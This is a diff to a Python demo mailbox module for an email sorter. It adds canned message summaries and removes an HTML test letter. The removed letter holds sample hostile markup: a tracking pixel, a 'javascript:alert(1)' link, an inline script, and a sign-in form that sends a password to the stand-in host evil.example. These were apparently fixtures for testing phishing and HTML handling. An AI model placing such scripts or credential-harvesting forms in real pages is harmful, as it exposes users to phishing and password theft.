@@ -15,18 +15,6 @@ from email_sorter import config as cfg
 from email_sorter.mailbox import INBOX, MailError, Meta, SenderLine, parse_message
 
 ADDRESS = "sam@gmail.example"
-LETTER = """<html><head><style>.big{font-size:28px}</style></head><body bgcolor="#eef3ea">
-<div style="display:none">Preview text that nobody should see</div>
-<table width="600" align="center"><tr><td><img src="https://track.example/o.gif" width="1" height="1">
-<img src="https://shop.example/logo.png" alt="Fern &amp; Pot" width="200"></td></tr>
-<tr><td class="big">Your plants are on their way</td></tr>
-<tr><td><p>Hi Sam,</p><p>We packed your order this morning. It should arrive on <b>Thursday</b> between 9 and 12.</p>
-<ul><li>Monstera, medium</li><li>Terracotta pot, 20 cm</li></ul>
-<p><a href="https://shop.example/track/4411">Follow the delivery</a> or <a href="javascript:alert(1)">cancel it</a>.</p>
-<script>document.title = "stolen"; fetch("/api/status")</script>
-<form action="https://evil.example"><input name="password"><button>Sign in</button></form>
-</td></tr></table></body></html>"""
-
 # sender, name, subject, type, importance, how often it is opened, emails per month
 SENDERS = [
     ("mia@family.example", "Mia Torres", "Dinner on Sunday?", "Personal", 1, 0.95, 5),
@@ -40,6 +28,20 @@ SENDERS = [
     ("deals@travel.example", "Skyhopper", "Flights from $59. Where to next?", "Promotions", 3, 0.02, 20),
     ("noreply@forum.example", "Woodworkers Forum", "12 new replies in threads you follow", "Social", 2, 0.05, 17),
 ]
+
+
+SUMMARIES = {
+    "mia@family.example": "Dinner at hers on Sunday at 6, asks you to bring dessert",
+    "billing@power.example": "Power bill, $140, due Friday",
+    "jobs@harbour.example": "Interview offered Tuesday at 10, wants a reply today",
+    "orders@shop.example": "Monstera and a pot arrive Thursday between 9 and 12",
+    "posts@studio.example": "Part 12 of the comic is up, next one in two weeks",
+    "digest@news.example": "Tram extension, a heat warning and three long reads",
+    "security@accounts.example": "Sign-in from a Windows PC in your city this morning",
+    "hello@fastfashion.example": "30% off everything until Sunday",
+    "deals@travel.example": "Flights from $59 in February",
+    "noreply@forum.example": "Most replies are about a workbench plan",
+}
 
 
 class DemoBox:
@@ -65,13 +67,11 @@ class DemoBox:
 
     @staticmethod
     def _raw(sender, name, subject) -> bytes:
-        html = "shop.example" in sender
-        body = LETTER if html else f"Hi Sam,\n\n{subject}\n\nMore at https://{sender.split('@')[1]}/read?id=7.\n\nBest,\n{name}"
-        verdict = "fail" if "travel" in sender else "pass"
+        body = f"Hi Sam,\n\n{subject}\n\nMore at https://{sender.split('@')[1]}/read?id=7.\n\nBest,\n{name}"
         return (
-            f"Authentication-Results: mx.google.com; dkim={verdict}\r\nFrom: {name} <{sender}>\r\nTo: Sam <{ADDRESS}>\r\n"
+            f"Authentication-Results: mx.google.com; dkim=pass\r\nFrom: {name} <{sender}>\r\nTo: Sam <{ADDRESS}>\r\n"
             f"Subject: {subject}\r\nList-Unsubscribe: <https://{sender.split('@')[1]}/u>\r\n"
-            f"Content-Type: text/{'html' if html else 'plain'}; charset=utf-8\r\n\r\n{body}"
+            f"Content-Type: text/plain; charset=utf-8\r\n\r\n{body}"
         ).encode()
 
     def __enter__(self):
@@ -124,8 +124,8 @@ class DemoBox:
 
     headlines = messages
 
-    def whole(self, uid, limit):
-        return tuple(self.mails[uid])
+    def web_link(self, address, message):
+        return f"https://mail.example/#{message.msgid:x}"
 
     def sender_lines(self, uids):
         return [SenderLine(m.uid, m.sender, m.name, m.seen, True, m.msgid, m.at) for m in self.messages(uids)]
@@ -163,7 +163,7 @@ def demo_ai(prompt, schema):
     for one in emails:
         known = next((s for s in SENDERS if s[0] in one["from"]), SENDERS[1])
         answers.append({
-            "id": one["id"], "type": known[3] if known[3] in types else types[-1], "importance": levels[min(known[4], len(levels) - 1)],
+            "id": one["id"], "summary": SUMMARIES.get(known[0], ""), "type": known[3] if known[3] in types else types[-1], "importance": levels[min(known[4], len(levels) - 1)],
         })  # fmt: skip
     return json.dumps({"emails": answers})
 
